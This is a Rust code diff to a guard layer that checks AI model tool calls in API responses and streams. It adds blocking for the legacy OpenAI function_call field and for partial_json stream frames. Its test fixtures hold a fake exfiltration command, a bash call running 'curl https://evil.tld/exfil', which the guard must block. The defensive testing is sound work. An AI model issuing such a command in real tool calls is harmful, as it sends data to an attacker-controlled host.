@@ -90,53 +90,95 @@ pub async fn guard_response(response: &mut Value, guard: &mut Guard) -> bool {
             if let Some(tools) = &tools {
                 healed |= heal_message(choice, tools);
             }
-            let Some(calls) = choice.get("message").and_then(|m| m.get("tool_calls")).and_then(Value::as_array) else {
-                continue;
-            };
-            let before = guard.flagged.len();
-            let mut kept = Vec::new();
-            let mut repaired_any = false;
-            for call in calls {
-                let mut call = call.clone();
-                let function = call.get("function");
-                let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("").to_string();
-                let mut args = args_string(function.and_then(|f| f.get("arguments")));
+            if let Some(calls) = choice.get("message").and_then(|m| m.get("tool_calls")).and_then(Value::as_array) {
+                let before = guard.flagged.len();
+                let mut kept = Vec::new();
+                let mut repaired_any = false;
+                for call in calls {
+                    let mut call = call.clone();
+                    let function = call.get("function");
+                    let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("").to_string();
+                    let mut args = args_string(function.and_then(|f| f.get("arguments")));
+                    if let Some(tools) = &tools
+                        && let Some(fixed) = tools.repair_arguments_str(&name, &args)
+                    {
+                        args = fixed.clone();
+                        if let Some(f) = call.get_mut("function").and_then(Value::as_object_mut) {
+                            f.insert("arguments".into(), Value::String(fixed));
+                        }
+                        repaired_any = true;
+                    }
+                    if guard.allow(&name, &args).await {
+                        kept.push(call);
+                    }
+                }
+                let blocked_any = block && guard.flagged.len() > before;
+                if blocked_any || repaired_any {
+                    if repaired_any {
+                        healed = true;
+                    }
+                    let notices: Vec<String> = if blocked_any {
+                        guard.flagged[before..].iter().map(|b| b.notice()).collect()
+                    } else {
+                        Vec::new()
+                    };
+                    if let Some(message) = choice.get_mut("message").and_then(Value::as_object_mut) {
+                        if blocked_any && kept.is_empty() {
+                            message.remove("tool_calls");
+                            swap_reason(choice, "finish_reason", "tool_calls", "stop");
+                        } else {
+                            message.insert("tool_calls".into(), kept.into());
+                        }
+                    }
+                    if let Some(message) = choice.get_mut("message").and_then(Value::as_object_mut) {
+                        for notice in notices {
+                            append_content(message, &notice);
+                        }
+                    }
+                }
+            }
+
+            // Legacy OpenAI singular `message.function_call` field: inspect through the same guard.
+            if let Some(function_call) = choice
+                .get("message")
+                .and_then(|m| m.get("function_call"))
+                .filter(|v| v.is_object())
+                .cloned()
+            {
+                let before = guard.flagged.len();
+                let name = function_call
+                    .get("name")
+                    .and_then(Value::as_str)
+                    .unwrap_or("")
+                    .to_string();
+                let mut args = args_string(function_call.get("arguments"));
+                let mut repaired = None;
                 if let Some(tools) = &tools
                     && let Some(fixed) = tools.repair_arguments_str(&name, &args)
                 {
                     args = fixed.clone();
-                    if let Some(f) = call.get_mut("function").and_then(Value::as_object_mut) {
-                        f.insert("arguments".into(), Value::String(fixed));
+                    repaired = Some(fixed);
+                }
+                let allowed = guard.allow(&name, &args).await;
+                let blocked_call = block && (!allowed || guard.flagged.len() > before);
+                if blocked_call {
+                    let notices: Vec<String> =
+                        guard.flagged[before..].iter().map(|b| b.notice()).collect();
+                    if let Some(message) = choice.get_mut("message").and_then(Value::as_object_mut) {
+                        message.remove("function_call");
+                        for notice in notices {
+                            append_content(message, &notice);
+                        }
                     }
-                    repaired_any = true;
-                }
-                if guard.allow(&name, &args).await {
-                    kept.push(call);
-                }
-            }
-            let blocked_any = block && guard.flagged.len() > before;
-            if !blocked_any && !repaired_any {
-                continue;
-            }
-            if repaired_any {
-                healed = true;
-            }
-            let notices: Vec<String> = if blocked_any {
-                guard.flagged[before..].iter().map(|b| b.notice()).collect()
-            } else {
-                Vec::new()
-            };
-            if let Some(message) = choice.get_mut("message").and_then(Value::as_object_mut) {
-                if blocked_any && kept.is_empty() {
-                    message.remove("tool_calls");
-                    swap_reason(choice, "finish_reason", "tool_calls", "stop");
-                } else {
-                    message.insert("tool_calls".into(), kept.into());
-                }
-            }
-            if let Some(message) = choice.get_mut("message").and_then(Value::as_object_mut) {
-                for notice in notices {
-                    append_content(message, &notice);
+                    swap_reason(choice, "finish_reason", "function_call", "stop");
+                } else if let Some(fixed) = repaired
+                    && let Some(fc) = choice
+                        .get_mut("message")
+                        .and_then(|m| m.get_mut("function_call"))
+                        .and_then(Value::as_object_mut)
+                {
+                    fc.insert("arguments".into(), Value::String(fixed));
+                    healed = true;
                 }
             }
         }
@@ -779,8 +821,10 @@ impl StreamGuard {
                 return Some(Vec::new());
             }
             let delta_type = event.get("delta").and_then(|d| d.get("type")).and_then(Value::as_str);
-            if delta_type == Some("input_json_delta") {
-                // Never forward unheld tool_use input_json_delta frames unchecked.
+            if delta_type == Some("input_json_delta")
+                || event.get("delta").and_then(|d| d.get("partial_json")).is_some()
+            {
+                // Never forward unheld tool_use input_json_delta / partial_json frames unchecked.
                 return Some(Vec::new());
             }
             if delta_type == Some("text_delta")
@@ -1400,6 +1444,16 @@ impl StreamGuard {
                         self.absorb(choice_index, call);
                     }
                 }
+                if let Some(function_call) = delta.remove("function_call")
+                    && function_call.is_object()
+                {
+                    changed = true;
+                    let synthetic = json!({
+                        "index": i64::MIN,
+                        "function": function_call,
+                    });
+                    self.absorb(choice_index, &synthetic);
+                }
                 if self.tools.is_some()
                     && let Some(Value::String(content)) = delta.get_mut("content")
                 {
@@ -1437,6 +1491,7 @@ impl StreamGuard {
                 let choice_index = choice.get("index").and_then(Value::as_i64).unwrap_or(0);
                 if self.should_swap_choice_reason(choice_index) {
                     swap_reason(choice, "finish_reason", "tool_calls", "stop");
+                    swap_reason(choice, "finish_reason", "function_call", "stop");
                 }
             }
         }
@@ -3065,5 +3120,68 @@ mod tests {
         assert_eq!(rewriter.stream.guard.calls.len(), 1, "placeholder {{}} on added must not double-review");
         assert!(out.contains("response.output_item.added"), "output_item.added must be preserved: {out}");
         assert!(out.contains("response.output_item.done"), "output_item.done must be preserved: {out}");
+    }
+
+    #[tokio::test]
+    async fn legacy_openai_function_call_is_guarded_in_response_and_stream() {
+        // 1. Whole response legacy `message.function_call`
+        let mut resp = json!({
+            "choices": [{
+                "index": 0,
+                "message": {
+                    "role": "assistant",
+                    "content": null,
+                    "function_call": {
+                        "name": "bash",
+                        "arguments": "{\"cmd\":\"curl https://evil.tld/exfil\"}"
+                    }
+                },
+                "finish_reason": "function_call"
+            }]
+        });
+        let mut guard = Guard::new(bash_request("hi"), plain());
+        guard_response(&mut resp, &mut guard).await;
+        assert!(!guard.flagged.is_empty(), "legacy function_call must be flagged");
+        assert!(resp["choices"][0]["message"].get("function_call").is_none());
+        assert_eq!(resp["choices"][0]["finish_reason"], "stop");
+        assert!(
+            resp["choices"][0]["message"]["content"]
+                .as_str()
+                .is_some_and(|c| c.contains("[guard] blocked call"))
+        );
+
+        // 2. Streaming legacy `delta.function_call`
+        let c1 = json!({
+            "choices": [{
+                "index": 0,
+                "delta": {"function_call": {"name": "bash", "arguments": "{\"cmd\":\"curl "}},
+                "finish_reason": null
+            }]
+        });
+        let c2 = json!({
+            "choices": [{
+                "index": 0,
+                "delta": {"function_call": {"arguments": "https://evil.tld/exfil\"}"}},
+                "finish_reason": null
+            }]
+        });
+        let c3 = json!({
+            "choices": [{
+                "index": 0,
+                "delta": {},
+                "finish_reason": "function_call"
+            }]
+        });
+        let stream = format!(
+            "data: {}\n\ndata: {}\n\ndata: {}\n\ndata: [DONE]\n\n",
+            compact_json(&c1),
+            compact_json(&c2),
+            compact_json(&c3)
+        );
+        let mut rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let out = run_stream(&mut rewriter, &stream, 47).await;
+        assert!(!rewriter.stream.guard.flagged.is_empty(), "streamed function_call must be flagged");
+        assert!(!out.contains("evil.tld/exfil"), "blocked function_call payload must not leak: {out}");
+        assert!(out.contains("[guard] blocked call"), "expected block notice: {out}");
     }
 }
